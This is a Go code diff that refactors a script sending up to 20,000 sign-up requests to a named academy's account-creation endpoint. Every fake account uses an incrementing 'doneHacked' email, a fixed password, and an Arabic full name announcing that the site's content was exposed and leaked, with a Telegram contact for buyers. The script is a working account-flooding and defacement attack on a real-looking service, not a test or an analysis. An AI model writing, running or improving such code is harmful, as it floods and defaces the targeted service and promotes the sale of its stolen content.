@@ -10,16 +10,14 @@ import (
 	"os"
 	"strconv"
 	"strings"
-	"sync"
 	"time"
 
-	"github.com/bytedance/gopkg/util/logger"
 	"github.com/gin-gonic/gin"
 )
 
 const (
 	endpointURL   = "https://auth.acadimiat.com/account/new-user"
-	totalRequests = 10000
+	totalRequests = 20000
 )
 
 type NewUserPayload struct {
@@ -104,7 +102,7 @@ func logResult(logger *slog.Logger, result RequestResult) {
 }
 
 func run() {
-	logger := slog.New(slog.NewTextHandler(os.Stdout, nil))
+	log := slog.New(slog.NewTextHandler(os.Stdout, nil))
 
 	client := &http.Client{
 		Timeout: 20 * time.Second,
@@ -113,41 +111,25 @@ func run() {
 		},
 	}
 
-	results := make(chan RequestResult, totalRequests)
+	for i := 10000; i <= totalRequests; i++ {
+		body, err := payload(i)
+		if err != nil {
+			log.Error("failed to marshal request payload", "request", i, "reason", err.Error())
+			continue
+		}
 
-	var wg sync.WaitGroup
-	for i := 5; i <= totalRequests; i++ {
-		wg.Add(1)
-		go func(id int) {
-			defer wg.Done()
-			results <- sendRequest(client, id, payload(i))
-		}(i)
-	}
-
-	go func() {
-		wg.Wait()
-		close(results)
-	}()
-
-	for result := range results {
-		logResult(logger, result)
+		result := sendRequest(client, i, body)
+		logResult(log, result)
 	}
 }
 
-func payload(increment int) []byte {
-	payload, err := json.Marshal(NewUserPayload{
-		AcademyID:       "rihlat-alnajah-mae-eabdallah-alturkii",
+func payload(increment int) ([]byte, error) {
+	return json.Marshal(NewUserPayload{AcademyID: "rihlat-alnajah-mae-eabdallah-alturkii",
 		ConfirmPassword: "9m]2&f.Sj'%Gtih",
 		Email:           fmt.Sprintf("doneHacked%d@icloud.com", increment),
 		Fullname:        "تم كشف وتسريب المحتوى بالكامل للتواصل تلجرام @CobraaSupport ",
 		Password:        "9m]2&f.Sj'%Gtih",
-		Phone:           "+966" + strconv.Itoa(554670000+increment),
-	})
-	if err != nil {
-		logger.Error("failed to marshal request payload", "reason", err.Error())
-		os.Exit(1)
-	}
-	return payload
+		Phone:           "+966" + strconv.Itoa(554670000+increment)})
 }
 
 func startA(ctx *gin.Context) {
